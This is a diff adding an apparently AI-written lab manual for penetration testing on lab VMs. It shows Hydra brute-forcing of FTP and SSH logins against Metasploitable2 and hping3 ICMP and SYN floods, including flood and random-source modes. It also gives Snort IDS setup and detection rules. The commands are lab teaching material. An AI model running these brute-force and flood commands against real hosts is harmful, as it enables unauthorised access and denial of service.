@@ -1,0 +1,186 @@
+---
+
+📘 VAPT LAB – EXECUTION MANUAL
+
+---
+
+1. Hydra Password Cracking
+
+Start VMs
+
+Start Kali Linux and Metasploitable2
+
+---
+
+Commands (Kali)
+
+locate unix_passwords.txt
+
+vi /opt/metasploit-framework/embedded/framework/data/wordlists/unix_passwords.txt
+
+Add:
+
+msfadmin
+
+---
+
+Run Hydra
+
+hydra -l msfadmin -P /opt/metasploit-framework/embedded/framework/data/wordlists/unix_passwords.txt <TARGET_IP>
+
+---
+
+FTP Login
+
+ftp 192.168.62.129
+
+ls
+cd vulnerable
+cd twiki20030201
+get TWiki20030201.tar.gz
+
+---
+
+SSH Login
+
+ssh -o HostKeyAlgorithms=+ssh-rsa,ssh-dss msfadmin@192.168.62.129
+
+---
+
+Multi-user Attack (optional)
+
+cp unix_passwords.txt users.txt
+vi users.txt
+
+hydra -L users.txt -P unix_passwords.txt 192.168.45.139 ftp
+
+---
+
+---
+
+2. DoS using Hping3
+
+Start VMs
+
+Kali Linux
+
+Ubuntu
+
+---
+
+Install & Start Snort (Ubuntu)
+
+sudo apt-get install snort -y
+
+sudo snort -A console -c /etc/snort/snort.conf
+
+---
+
+Ping Test (Kali)
+
+ping 192.168.62.133
+
+---
+
+Hping3 Commands (Ping Flood)
+
+sudo hping3 -1 -c 1 192.168.62.133
+sudo hping3 -1 -c 1 -i 5 192.168.62.133
+sudo hping3 -1 --faster 192.168.62.133
+sudo hping3 -1 --rand-source 192.168.62.133
+
+---
+
+SYN Flood
+
+sudo hping3 -S -c 1 -p 80 192.168.62.129
+sudo hping3 -S -c 1 -p 80 -i 5 192.168.62.129
+sudo hping3 -S --flood -p 80 192.168.62.129
+
+---
+
+---
+
+3. Snort IDS Detection
+
+Start VMs
+
+Ubuntu
+
+Kali
+
+---
+
+Install Snort (Ubuntu)
+
+sudo apt-get install snort
+
+---
+
+Find Interface
+
+/sbin/route -n
+
+---
+
+Configure
+
+cd /etc/snort
+vi snort.conf
+
+---
+
+Add Rules
+
+cd /etc/snort/rules
+vi local.rules
+
+Paste:
+
+alert icmp $EXTERNAL_NET any -> $HOME_NET any (msg:"ICMP detected"; sid:5889; rev:1;)
+alert tcp any any -> $HOME_NET 21 (msg:"FTP attempted"; sid:60001; rev:1;)
+alert tcp any any -> $HOME_NET 22 (msg:"SSH attempted"; sid:600022; rev:1;)
+
+---
+
+Test Config
+
+sudo snort -T -c /etc/snort/snort.conf
+
+---
+
+Run Snort
+
+sudo snort -A console -c /etc/snort/snort.conf
+
+---
+
+Attack from Kali
+
+ping 192.168.111.133
+
+ftp 192.168.111.133
+
+ssh ubuntu@192.168.111.133
+
+---
+
+---
+
+✅ Save in Ubuntu
+
+nano vapt_manual.txt
+
+Paste everything → Save:
+
+CTRL + O → Enter
+CTRL + X
+
+---
+
+This version is exactly what you asked: ✔ No theory
+✔ No extra explanation
+✔ Only commands + minimal steps
+✔ Anyone can run directly
+
+---
